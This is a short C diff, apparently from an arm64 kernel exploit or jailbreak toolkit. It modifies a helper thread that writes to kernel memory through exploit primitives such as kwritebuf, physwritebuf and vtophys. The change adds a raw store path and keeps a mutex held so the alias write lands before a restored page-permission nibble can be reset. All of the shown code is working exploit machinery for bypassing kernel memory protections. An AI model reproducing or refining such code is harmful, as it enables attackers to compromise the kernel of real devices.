@@ -216,30 +216,39 @@ static void *papt_helper_main(void *arg)
 			__asm__ volatile("yield" ::: "memory");
 		}
 		PaptRequest reqCopy = gPaptReq;
-		pthread_mutex_unlock(&gPaptStateMutex);
 
-		// No diagnostic syscalls here: the first kernel write must happen
-		// before anything can reset the restored PPERM nibble.
+		// Keep gPaptStateMutex held across the store: unlocking it is an
+		// extra libc path before the alias write. The dispatcher does not
+		// take this mutex until after it has released stage 2.
+		// No diagnostic syscalls here before the raw carrier sends: the
+		// first alias write must happen before anything can reset the
+		// restored PPERM nibble.
 		int pr = 0;
 		for (int i = 0; i < reqCopy.count; i++) {
 			PaptChunk *c = &reqCopy.chunks[i];
 			uint64_t dst = c->alias ? c->alias : c->kaddr;
-			int r = gPrimitives.kwritebuf(dst, c->src, c->size);
+			int r;
+			if (gPrimitives.papt_raw_store) {
+				r = gPrimitives.papt_raw_store(dst, c->src, c->size);
+			} else {
+				r = gPrimitives.kwritebuf(dst, c->src, c->size);
+			}
 			c->result = r;
 			if (r != 0 && pr == 0) pr = r;
 		}
 		if (reqCopy.doLog) {
-			termdiag("papt_helper: completed count=%d result=%d",
-				reqCopy.count, pr);
+			termdiag("papt_helper: completed count=%d result=%d raw=%p",
+				reqCopy.count, pr, (void *)gPrimitives.papt_raw_store);
 		}
 
-		pthread_mutex_lock(&gPaptStateMutex);
 		for (int i = 0; i < reqCopy.count; i++) {
 			gPaptReq.chunks[i].result = reqCopy.chunks[i].result;
 		}
 		gPaptReq.result = pr;
 		gPaptReqDone = 1;
 		pthread_cond_broadcast(&gPaptDoneCond);
+		// Top of loop re-checks gPaptReqPending with the mutex still held;
+		// pthread_cond_wait releases it for the dispatcher to collect results.
 	}
 	return NULL;
 }
@@ -400,8 +409,9 @@ static int papt_dispatch_chunks(PaptRequest *req)
 void primitives_set_papt_writes(bool enabled)
 {
 	gUsePaptWrites = enabled;
-	termdiag("primitives_set_papt_writes enabled=%d kread=%p kwrite=%p physwrite=%p phystokv=%p vtophys=%p",
+	termdiag("primitives_set_papt_writes enabled=%d kread=%p kwrite=%p raw=%p physwrite=%p phystokv=%p vtophys=%p",
 		enabled, (void *)gPrimitives.kreadbuf, (void *)gPrimitives.kwritebuf,
+		(void *)gPrimitives.papt_raw_store,
 		(void *)gPrimitives.physwritebuf, (void *)gPrimitives.phystokv, (void *)gPrimitives.vtophys);
 }
 
